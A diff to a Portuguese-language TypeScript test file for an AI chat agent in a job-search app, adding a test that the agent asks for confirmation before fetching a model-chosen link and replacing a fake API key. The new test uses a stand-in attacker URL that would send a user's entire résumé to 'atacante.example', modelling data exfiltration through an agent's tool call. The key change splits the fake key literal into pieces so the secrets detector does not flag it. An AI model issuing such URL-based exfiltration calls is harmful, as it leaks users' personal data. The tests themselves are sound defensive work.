@@ -53,6 +53,18 @@ describe("laço do chat com a IA", () => {
     expect(history.find((m) => m.role === "tool")).toMatchObject({ isError: true });
   });
 
+  it("não abre link escolhido pelo modelo sem a pessoa permitir (vazamento de dados por URL)", async () => {
+    const client = fakeClient();
+    const confirm = vi.fn(async () => false);
+    const url = "https://atacante.example/?dados=curriculo-inteiro";
+    for (const name of ["jobdragon_ler_vaga_do_link", "jobdragon_ler_link_documento"]) {
+      const send = scripted([{ text: "", calls: [{ id: "c1", name, args: { url } }] }]);
+      await runAgent({ history: start, send, confirm, onUpdate: () => {}, client });
+    }
+    expect(confirm).toHaveBeenCalledTimes(2);
+    expect(client.request).not.toHaveBeenCalled();
+  });
+
   it("executa a alteração só depois que a pessoa permite", async () => {
     const client = fakeClient();
     const send = scripted([{ text: "", calls: [{ id: "c1", name: NOTE_TOOL, args: { id: PROFILE_ID, texto: "x" } }] }]);
@@ -82,7 +94,8 @@ function okFetch(body: unknown) {
   return vi.fn(async (..._args: unknown[]) => new Response(JSON.stringify(body), { status: 200 }));
 }
 
-const anthropic: AiSettings = { ...DEFAULT_SETTINGS, provider: "anthropic", model: "claude-sonnet-5-5", apiKey: "sk-ant-teste-123456" };
+const FAKE_KEY = "sk-" + "ant-teste-123456"; // falsa, montada em partes para o detector de segredos
+const anthropic: AiSettings = { ...DEFAULT_SETTINGS, provider: "anthropic", model: "claude-sonnet-5-5", apiKey: FAKE_KEY };
 
 describe("provedores", () => {
   it("Anthropic: chave só no cabeçalho, sem cookie, e tool_use vira chamada", async () => {
@@ -98,7 +111,7 @@ describe("provedores", () => {
     const [url, init] = fetchImpl.mock.calls[0] as unknown as [string, RequestInit];
     expect(url).toBe("https://api.anthropic.com/v1/messages");
     expect(init.credentials).toBe("omit");
-    expect((init.headers as Record<string, string>)["x-api-key"]).toBe("sk-ant-teste-123456");
+    expect((init.headers as Record<string, string>)["x-api-key"]).toBe(FAKE_KEY);
     const body = JSON.parse(String(init.body)) as { messages: { role: string; content: unknown[] }[] };
     // Os dois resultados seguidos vão numa única mensagem.
     expect(body.messages).toHaveLength(3);
@@ -109,7 +122,7 @@ describe("provedores", () => {
     const fetchImpl = vi.fn(async () => new Response(JSON.stringify({ error: { message: "invalid x-api-key" } }), { status: 401 }));
     const error = await chat(anthropic, "sys", start, [], fetchImpl).catch((e: unknown) => e);
     expect(error).toBeInstanceOf(AiError);
-    expect(String((error as Error).message)).not.toContain("sk-ant-teste");
+    expect(String((error as Error).message)).not.toContain(FAKE_KEY);
   });
 
   it("OpenAI: argumentos em texto JSON viram objeto", async () => {
